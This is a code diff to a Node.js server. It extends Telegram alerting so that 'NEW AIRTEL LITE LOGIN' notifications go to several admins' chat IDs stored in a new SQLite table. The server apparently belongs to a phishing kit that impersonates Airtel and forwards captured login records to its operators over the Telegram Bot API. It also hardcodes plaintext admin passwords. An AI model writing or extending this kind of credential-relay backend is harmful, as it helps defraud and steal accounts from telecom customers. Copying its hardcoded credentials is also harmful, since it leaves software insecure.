@@ -56,6 +56,15 @@ db.exec(`
     )
 `);
 
+// Create new table for per-user telegram configs
+db.exec(`
+    CREATE TABLE IF NOT EXISTS telegram_users (
+        username TEXT PRIMARY KEY,
+        chat_id TEXT,
+        created_at DATETIME DEFAULT CURRENT_TIMESTAMP
+    )
+`);
+
 // Admin credentials
 const ADMINS = {
     'Timo': 'timo542',
@@ -103,6 +112,31 @@ function saveTelegramConfig(botToken, chatId = null) {
     }
 }
 
+// Get all telegram user chat IDs
+function getAllTelegramUsers() {
+    return db.prepare('SELECT * FROM telegram_users').all();
+}
+
+// Save telegram chat ID for a specific admin user
+function saveTelegramUser(username, chatId) {
+    const existing = db.prepare('SELECT * FROM telegram_users WHERE username = ?').get(username);
+    if (existing) {
+        db.prepare('UPDATE telegram_users SET chat_id = ? WHERE username = ?').run(chatId, username);
+    } else {
+        db.prepare('INSERT INTO telegram_users (username, chat_id) VALUES (?, ?)').run(username, chatId);
+    }
+}
+
+// Get telegram config for specific user
+function getTelegramUser(username) {
+    return db.prepare('SELECT * FROM telegram_users WHERE username = ?').get(username);
+}
+
+// Remove telegram config for user
+function removeTelegramUser(username) {
+    db.prepare('DELETE FROM telegram_users WHERE username = ?').run(username);
+}
+
 async function getBotUsername(botToken) {
     try {
         const response = await fetch(`https://api.telegram.org/bot${botToken}/getMe`);
@@ -129,7 +163,7 @@ async function getLatestChatId(botToken) {
 
 async function sendTelegramNotification(appData) {
     const config = getTelegramConfig();
-    if (!config || !config.chat_id) return false;
+    if (!config || !config.bot_token) return false;
     
     const isResend = appData.isResend ? ' 🔄 (RESEND)' : '';
     let headerText = '🚨 *NEW AIRTEL LITE LOGIN*';
@@ -158,20 +192,41 @@ async function sendTelegramNotification(appData) {
 
 🕐 *Time:* ${new Date().toLocaleString()}`;
     
-    try {
-        const response = await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({
-                chat_id: config.chat_id,
-                text: message,
-                parse_mode: 'Markdown'
-            })
-        });
-        return response.ok;
-    } catch (e) {
-        return false;
+    // Get all configured telegram users
+    const telegramUsers = getAllTelegramUsers();
+    
+    // Also include legacy config chat_id if exists
+    const chatIds = [];
+    if (config.chat_id) {
+        chatIds.push(config.chat_id);
     }
+    telegramUsers.forEach(user => {
+        if (user.chat_id && !chatIds.includes(user.chat_id)) {
+            chatIds.push(user.chat_id);
+        }
+    });
+    
+    if (chatIds.length === 0) return false;
+    
+    // Send to all chat IDs
+    let success = false;
+    for (const chatId of chatIds) {
+        try {
+            const response = await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: chatId,
+                    text: message,
+                    parse_mode: 'Markdown'
+                })
+            });
+            if (response.ok) success = true;
+        } catch (e) {
+            console.log('Failed to send to chat:', chatId);
+        }
+    }
+    return success;
 }
 
 function adminRequired(req, res, next) {
@@ -556,12 +611,20 @@ app.get('/api/records', adminRequired, (req, res) => {
 
 app.get('/api/admin/telegram-status', adminRequired, (req, res) => {
     const config = getTelegramConfig();
-    if (config && config.chat_id) {
-        return res.json({ configured: true, has_token: true });
-    } else if (config && config.bot_token) {
-        return res.json({ configured: false, has_token: true });
+    const username = req.session.adminUsername;
+    const userConfig = getTelegramUser(username);
+    
+    if (config && config.bot_token) {
+        // Has bot token
+        if (userConfig && userConfig.chat_id) {
+            // This user is configured
+            return res.json({ configured: true, has_token: true, username: username });
+        } else {
+            // Bot token exists but this user not connected
+            return res.json({ configured: false, has_token: true, username: username });
+        }
     }
-    res.json({ configured: false, has_token: false });
+    res.json({ configured: false, has_token: false, username: username });
 });
 
 app.post('/api/admin/save-bot-token', adminRequired, async (req, res) => {
@@ -598,9 +661,17 @@ app.post('/api/admin/confirm-telegram', adminRequired, async (req, res) => {
         return res.status(400).json({ success: false, error: 'Bot token not set' });
     }
     
+    const username = req.session.adminUsername;
     const chatId = await getLatestChatId(config.bot_token);
+    
     if (chatId) {
-        saveTelegramConfig(config.bot_token, chatId);
+        // Save for this specific user
+        saveTelegramUser(username, chatId);
+        
+        // Also save to legacy config if not set
+        if (!config.chat_id) {
+            saveTelegramConfig(config.bot_token, chatId);
+        }
         
         try {
             await fetch(`https://api.telegram.org/bot${config.bot_token}/sendMessage`, {
@@ -608,12 +679,12 @@ app.post('/api/admin/confirm-telegram', adminRequired, async (req, res) => {
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
                     chat_id: chatId,
-                    text: '✅ Telegram notifications activated for Airtel Lite!\n\nYou will now receive instant alerts.'
+                    text: `✅ Telegram notifications activated for ${username}!\n\nYou will now receive instant alerts.`
                 })
             });
         } catch (e) {}
         
-        return res.json({ success: true, message: 'Telegram connected successfully!' });
+        return res.json({ success: true, message: `Telegram connected for ${username}!` });
     }
     
     res.status(400).json({ success: false, error: 'No messages found. Please send /start to the bot first.' });
